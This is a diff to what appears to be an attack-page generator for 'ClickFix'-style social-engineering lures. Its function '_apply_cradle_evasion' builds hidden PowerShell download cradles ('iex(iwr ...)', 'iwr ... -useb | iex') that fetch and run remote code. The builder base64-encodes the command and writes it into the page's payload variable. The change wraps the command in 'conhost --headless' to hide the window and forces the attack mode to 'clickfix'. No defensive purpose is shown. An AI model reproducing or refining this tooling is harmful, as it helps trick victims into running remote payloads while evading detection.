@@ -478,7 +478,7 @@ def _apply_cradle_evasion():
             download_url = url
         cmd = f'iex(iwr {download_url})'
         enc = base64.b64encode(cmd.encode('utf-16-le')).decode()
-        new_line = f'let PAYLOAD_COMMAND = `powershell -w 1 -e {enc}`;'
+        new_line = f'let PAYLOAD_COMMAND = `conhost --headless powershell -w 1 -e {enc}`;'
     elif _weapon_flags['lolbin']:
         _remove_loader_js()
         _remove_run_cmd()
@@ -501,7 +501,7 @@ def _apply_cradle_evasion():
                 f'`powershell -w hidden -c "iwr {url} -useb | iex"`;'
             )
     html = html[:m.start()] + new_line + html[m.end():]
-    mode = 'filefix' if _weapon_flags['defender'] else 'clickfix'
+    mode = 'clickfix'
     mode_line = f"let ATTACK_MODE = '{mode}';"
     html = _ATTACK_MODE_RE.sub(mode_line, html)
     index.write_text(html)
